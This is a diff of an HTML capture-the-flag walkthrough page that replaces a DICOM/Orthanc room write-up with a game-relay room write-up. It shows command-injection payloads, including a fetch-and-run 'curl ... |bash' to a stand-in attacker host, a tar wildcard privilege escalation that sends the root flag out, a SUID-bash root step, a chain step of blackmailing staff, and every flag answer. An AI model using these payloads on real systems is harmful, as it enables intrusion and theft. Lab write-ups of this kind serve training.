-<span class="prompt">&gt;&gt;&gt;</span> ds.SamplesPerPixel = 1
-<span class="prompt">&gt;&gt;&gt;</span> ds.PhotometricInterpretation = "MONOCHROME2"
-<span class="prompt">&gt;&gt;&gt;</span> ds.BitsAllocated = ds.BitsStored = 8
-<span class="prompt">&gt;&gt;&gt;</span> ds.HighBit = 7
-<span class="prompt">&gt;&gt;&gt;</span> ds.PixelRepresentation = 0
-<span class="prompt">&gt;&gt;&gt;</span> ds.PixelData = b"\0" * 64
+<span class="cmt"># root's maintenance runner picks it up within seconds</span>
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; ls -la /bin/bash"
+-rwsr-xr-x 1 root root 1446024 /bin/bash
 
-<span class="cmt"># storescp drops this into an unquoted shell command</span>
-<span class="prompt">&gt;&gt;&gt;</span> ds.InstitutionName = "x;curl -s http://&lt;ATTACKER&gt;:8000/s|bash;"
-<span class="prompt">&gt;&gt;&gt;</span> ds.save_as("inj.dcm", write_like_original=False)</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Send It &middot; Foothold as orthanc</span>
-          <button class="copy-btn" type="button" data-copy-target="foothold-code">Copy</button>
-        </div>
-        <pre id="foothold-code"><span class="prompt">$</span> storescu -v -aet HAYWRD_XR1 -aec CCPACS7QK2XM4RT9 &lt;TARGET&gt; 11112 inj.dcm
-I: Received Store Response (Success)
-
-<span class="cmt"># s.sh served to the target by the fetch-and-run payload</span>
-#!/bin/bash
-id
-cat /var/lib/orthanc/user.txt
-
-<span class="cmt"># -&gt; uid=116(orthanc) gid=123(orthanc) groups=123(orthanc)
-# -&gt; THM{th1s_institut1on_run5_sh3lls}</span></pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Root &middot; tar Wildcard in the Backup Cron</span>
-          <button class="copy-btn" type="button" data-copy-target="root-code">Copy</button>
-        </div>
-        <pre id="root-code"><span class="cmt"># /etc/cron.d/orthanc-backup
-# */5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh
-#
-# /opt/cypher-imaging/bin/backup-archive.sh
-# cd /var/lib/orthanc/archive &amp;&amp; tar czf /var/backups/orthanc-archive.tgz *</span>
-
-<span class="prompt">orthanc@tryhackme$</span> cd /var/lib/orthanc/archive
-
-<span class="prompt">orthanc@tryhackme$</span> cat &gt; exploit.sh &lt;&lt;'EOF'
-#!/bin/bash
-cp /root/root.txt /var/lib/orthanc/archive/root_flag.txt
-chmod 644 /var/lib/orthanc/archive/root_flag.txt
-curl -s --data-binary @/root/root.txt http://&lt;ATTACKER&gt;:8000/rootflag
-EOF
-<span class="prompt">orthanc@tryhackme$</span> chmod +x exploit.sh
-
-<span class="cmt"># filenames become tar options on the next wildcard expansion</span>
-<span class="prompt">orthanc@tryhackme$</span> touch -- '--checkpoint=1'
-<span class="prompt">orthanc@tryhackme$</span> touch -- '--checkpoint-action=exec=sh exploit.sh'
-
-<span class="cmt"># next 5-minute tick: tar runs exploit.sh as root
-# -&gt; THM{d4shing_thr0ugh_th3_sh3ll}</span></pre>
+<span class="cmt"># and root is yours</span>
+<span class="prompt">$</span> curl ... --data-urlencode "household=test; /bin/bash -p -c 'cat /root/root.txt'"
+THM{the_yeti_trusted_too_soon}</pre>
       </div>
 
       <div id="chain" class="table-wrap">
@@ -656,40 +577,34 @@ EOF
           </thead>
           <tbody>
             <tr>
-              <td><strong>1 &middot; OSINT</strong></td>
-              <td>Public posts and handle reuse</td>
-              <td>Town Cryer, Trekkie, Handle Hunter</td>
-              <td><span class="tag-cell ok">RidgeRunner_84 = Ben Dit</span></td>
+              <td><strong>1 &middot; Forge</strong></td>
+              <td>Secret shipped to client</td>
+              <td><code>static/game.js</code> &middot; <code>SCORE_SECRET</code></td>
+              <td><span class="tag-cell warn">Any score signable</span></td>
             </tr>
             <tr>
-              <td><strong>2 &middot; Credential reuse</strong></td>
-              <td>"Word + year" password, no lockout</td>
-              <td><code>cherrypie</code> + year &rarr; <code>Cherrypie1991</code></td>
-              <td><span class="tag-cell warn">PeakBook inbox</span></td>
+              <td><strong>2 &middot; Foothold</strong></td>
+              <td>OS command injection</td>
+              <td><code>/api/recover</code> &middot; <code>household</code> param</td>
+              <td><span class="tag-cell ok">RCE as relay</span></td>
             </tr>
             <tr>
-              <td><strong>3 &middot; Coercion</strong></td>
-              <td>Blackmailed staff photographs a console</td>
-              <td>RadiantView screenshot</td>
-              <td><span class="tag-cell warn">AE title leaked</span></td>
+              <td><strong>3 &middot; Notes</strong></td>
+              <td>Secrets left in enum output</td>
+              <td><code>flag_enum.txt</code></td>
+              <td><span class="tag-cell ok">Flag recovered</span></td>
             </tr>
             <tr>
-              <td><strong>4 &middot; DICOM</strong></td>
-              <td>Unauthenticated C-STORE from any AE</td>
-              <td><code>echoscu</code> + <code>storescu</code></td>
-              <td><span class="tag-cell ok">Write primitive</span></td>
+              <td><strong>4 &middot; Creds</strong></td>
+              <td>Deterministic password derivation</td>
+              <td><code>keygen.py</code> &middot; hostname + fixed salt</td>
+              <td><span class="tag-cell warn">Operator password known</span></td>
             </tr>
             <tr>
-              <td><strong>5 &middot; RCE</strong></td>
-              <td><code>InstitutionName</code> into <code>os.execute</code></td>
-              <td>Crafted DICOM &rarr; fetch-and-run</td>
-              <td><span class="tag-cell ok">orthanc &rarr; user flag</span></td>
-            </tr>
-            <tr>
-              <td><strong>6 &middot; Root</strong></td>
-              <td><code>tar czf ... *</code> in a writable dir</td>
-              <td><code>--checkpoint-action=exec</code></td>
-              <td><span class="tag-cell ok">root flag</span></td>
+              <td><strong>5 &middot; Root</strong></td>
+              <td>Root runner trusts operator-owned files</td>
+              <td><code>relay-maintenance-runner.py</code></td>
+              <td><span class="tag-cell ok">SUID bash &rarr; root</span></td>
             </tr>
           </tbody>
         </table>
@@ -705,28 +620,28 @@ EOF
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Flags</p>
-          <p class="hud faint rhs">Verified &middot; Both Flags Captured</p>
+          <p class="hud faint rhs">Verified · All 5 Flags Captured</p>
         </div>
       </div>
 
       <div class="split-cta">
         <div class="split-panel">
-          <p class="hud app-hl">Room Complete &middot; forum &rarr; PeakBook &rarr; Orthanc &rarr; root</p>
-          <h3>The doctor was the way in — <span class="app-hl">the metadata was the shell.</span></h3>
+          <p class="hud app-hl">Room Complete &middot; relay &rarr; operator &rarr; root</p>
+          <h3>The game was never winnable — <span class="app-hl">the box was.</span></h3>
           <p>
-            Two trust failures carry the box: a PACS that accepts unauthenticated C-STORE from any AE title, and a storage hook that passes a DICOM header field into a shell. Then a root-owned backup script hands the service account one more privilege boundary to cross.
+            Five chained flaws take you from a game you can't honestly win to a root shell: a client-exposed signing key, a textbook shell injection, secrets left behind in a previous session's trail, a password that never changes between re-images, and a "privileged helper" that trusts anything an unprivileged account hands it.
           </p>
           <ul class="check-row hud">
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>OSINT Done</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>AE Title Recovered</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Shell as orthanc</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Root Achieved</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>HMAC Forged</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>RCE as relay</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Operator Pivot</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Root via SUID</li>
           </ul>
         </div>
         <div class="flag-box">
           <p class="hud">Final Flag &middot; Root</p>
-          <code class="flag-val">THM{d4shing_thr0ugh_th3_sh3ll}</code>
-          <button class="btn copy-flag" type="button" data-flag-index="1">
+          <code class="flag-val">THM{the_yeti_trusted_too_soon}</code>
+          <button class="btn copy-flag" type="button" data-flag-index="4">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
             <span>Copy Flag</span>
           </button>
@@ -736,32 +651,52 @@ EOF
       <div class="answers-grid">
         <div class="acard">
           <div>
-            <p class="hud faint">AE Title</p>
-            <p class="acard-q">The Called AE title from the RadiantView console.</p>
+            <p class="hud faint">Flag 1</p>
+            <p class="acard-q">Claim the prize the game always promised.</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">CCPACS7QK2XM4RT9</span>
-            <button class="copy-btn" type="button" data-copy-val="CCPACS7QK2XM4RT9">Copy</button>
+            <span class="acard-val">THM{never_trust_a_client_side_scoreboard}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{never_trust_a_client_side_scoreboard}">Copy</button>
           </div>
         </div>
         <div class="acard">
           <div>
-            <p class="hud faint">Flag 1 &middot; User</p>
-            <p class="acard-q">The clinic's own service account leaves it where you can read it.</p>
+            <p class="hud faint">Flag 2</p>
+            <p class="acard-q">Your first foothold on the machine.</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{th1s_institut1on_run5_sh3lls}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{th1s_institut1on_run5_sh3lls}">Copy</button>
+            <span class="acard-val">THM{the_stream_gives_up_its_files}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{the_stream_gives_up_its_files}">Copy</button>
           </div>
         </div>
         <div class="acard">
           <div>
-            <p class="hud faint">Flag 2 &middot; Root</p>
-            <p class="acard-q">The backup cron hands root the same trick.</p>
+            <p class="hud faint">Flag 3</p>
+            <p class="acard-q">The relay left notes to itself.</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{d4shing_thr0ugh_th3_sh3ll}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{d4shing_thr0ugh_th3_sh3ll}">Copy</button>
+            <span class="acard-val">THM{the_key_was_hiding_in_the_comments}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{the_key_was_hiding_in_the_comments}">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Flag 4</p>
+            <p class="acard-q">The same recipe, every time.</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">THM{same_recipe_every_time}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{same_recipe_every_time}">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Flag 5</p>
+            <p class="acard-q">Who really runs the relay.</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">THM{the_yeti_trusted_too_soon}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{the_yeti_trusted_too_soon}">Copy</button>
           </div>
         </div>
       </div>
@@ -772,18 +707,21 @@ EOF
 <footer>
   <div class="frame">
     <div class="fbottom">
-      <p class="hud faint">TryHackMe Sidequests 2026 — SQ3: Doctors Orders Writeup</p>
-      <p class="hud faint"><a href="aocsidequest2026.html">&larr; Sidequests 2026 Hub</a> · <a href="tryhackme.html">THM Walkthroughs</a></p>
+      <p class="hud faint">TryHackMe Sidequests 2026 — SQ1: The Unwinnable Game Writeup</p>
+      <p class="hud faint"><a href="../aocsidequest2026.html">&larr; Sidequests 2026 Hub</a> · <a href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">tryhackme.com/room/sq1-the-unwinnable-game-se4d &#8599;</a></p>
     </div>
   </div>
 </footer>
 
 <script>
 var FLAGS = [
-  'THM{th1s_institut1on_run5_sh3lls}',
-  'THM{d4shing_thr0ugh_th3_sh3ll}'
+  'THM{never_trust_a_client_side_scoreboard}',
+  'THM{the_stream_gives_up_its_files}',
+  'THM{the_key_was_hiding_in_the_comments}',
+  'THM{same_recipe_every_time}',
+  'THM{the_yeti_trusted_too_soon}'
 ];
-var ROOM_URL = 'https://tryhackme.com/room/sq3-doctors-orders-4dtbmvsp';
+var ROOM_URL = 'https://tryhackme.com/room/sq1-the-unwinnable-game-se4d';
 
 function $(s, c){ return (c||document).querySelector(s); }
 function $$(s, c){ return Array.prototype.slice.call((c||document).querySelectorAll(s)); }
